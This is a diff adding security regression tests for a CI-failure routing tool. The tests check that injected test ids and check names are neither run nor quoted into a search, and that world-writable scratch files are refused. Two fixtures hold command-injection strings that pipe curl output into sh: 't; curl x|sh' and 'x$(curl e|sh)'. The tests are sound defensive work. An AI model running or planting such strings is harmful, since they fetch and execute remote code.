@@ -363,6 +363,27 @@ class RouteTests(unittest.TestCase):
                                   "unit": ("known-failure", None)})
         self.assertEqual(payload["unmatched"], ["build"])
 
+    def test_an_unsafe_test_id_never_reproduces(self):
+        # SEC-1 on PR #284: a test id is outside text; one a shell reads specially is never run.
+        status = _status_with({"check": "unit", "name": "unit", "base_result": "passing"},
+                              {"check": "e2e", "name": "e2e", "base_result": "passing"})
+        payload, routes = self._routes(status, _diagnosis(
+            "- `unit` · cause: pr · intent: regression · tests: `tests/test_a.py::T::test_x[1-2]`, `Suite/testY` — e",
+            "- `e2e` · cause: pr · intent: regression · tests: `t; curl x|sh` — e",
+        ))
+        self.assertEqual(routes, {"unit": ("reproduce", None), "e2e": ("card", "unreadable")})
+
+    def test_search_terms_keep_only_what_is_safe_to_single_quote(self):
+        # SEC-2 on PR #284: the known-issue search single-quotes each term, so a quote, `$` or backtick never reaches it.
+        status = _status_with({"check": "lint (3.9)", "name": "lint (3.9)", "base_result": "failing"},
+                              {"check": "x$(curl e|sh)", "name": "x$(curl e|sh)", "base_result": "failing"})
+        payload, routes = self._routes(status, _diagnosis(
+            "- `lint (3.9)` · cause: base · intent: - · tests: `tests.test_x`, `it's` — e",
+            "- `x$(curl e|sh)` · cause: base · intent: - · tests: (none identified) — e",
+        ))
+        self.assertEqual(routes, {"lint (3.9)": ("known-failure", None), "x$(curl e|sh)": ("known-failure", None)})
+        self.assertEqual([r["search_terms"] for r in payload["routes"]], [["lint (3.9)", "tests.test_x"], []])
+
     def test_no_failing_check_is_no_route(self):
         payload, _routes = self._routes({"failing": []}, _diagnosis("code: AMBIGUOUS"))
         self.assertEqual(payload["routes"], [])
@@ -383,6 +404,37 @@ class CliTests(_Base):
                 result = self._run(argv)
                 self.assertEqual(result.returncode, 2, msg=result.stdout + result.stderr)
                 self.assertEqual(result.stdout.strip(), "")
+
+    def test_an_untrusted_scratch_dir_reads_nothing(self):
+        # SEC-3 on PR #284: a scratch dir another account can write is never read or written.
+        os.chmod(self.scratch, 0o777)
+        self.addCleanup(os.chmod, self.scratch, 0o700)
+        payload, notices = self._status("ci_failures_red")
+        self.assertEqual((payload["presence"], payload["failing"], payload["status_path"]), ("unknown", [], None))
+        self.assertTrue(any(n.startswith("CI_SCRATCH_UNTRUSTED:") for n in notices))
+        self.assertFalse((Path(self.scratch) / "ci" / "status.json").exists())
+
+    def test_logs_and_route_refuse_a_file_another_account_can_write(self):
+        status_path = Path(self.scratch) / "status.json"
+        status_path.write_text(json.dumps(_status_with({"check": "unit", "name": "unit", "base_result": "failing"})))
+        verdict = Path(self.scratch) / "verdict.md"
+        verdict.write_text(_diagnosis("- `unit` · cause: base · intent: - · tests: (none identified) — x"),
+                           encoding="utf-8")
+        ok = self._run(["route", "--status", str(status_path), "--diagnosis", str(verdict)])
+        self.assertEqual(ok.returncode, 0, msg=ok.stderr)  # positive control: the same files, trusted
+        for target in (status_path, verdict):
+            with self.subTest(target=target.name):
+                os.chmod(target, 0o666)
+                try:
+                    for argv in (["route", "--status", str(status_path), "--diagnosis", str(verdict)],
+                                 ["logs", "octo/widgets", "--status", str(status_path), "--scratch", self.scratch]):
+                        result = self._run(argv)
+                        if argv[0] == "logs" and target == verdict:
+                            continue
+                        self.assertEqual(result.returncode, 2, msg=result.stdout + result.stderr)
+                        self.assertIn("CI_SCRATCH_UNTRUSTED", result.stderr)
+                finally:
+                    os.chmod(target, 0o644)
 
     def test_route_cli_reads_the_status_file_and_the_verdict(self):
         status_path = Path(self.scratch) / "status.json"
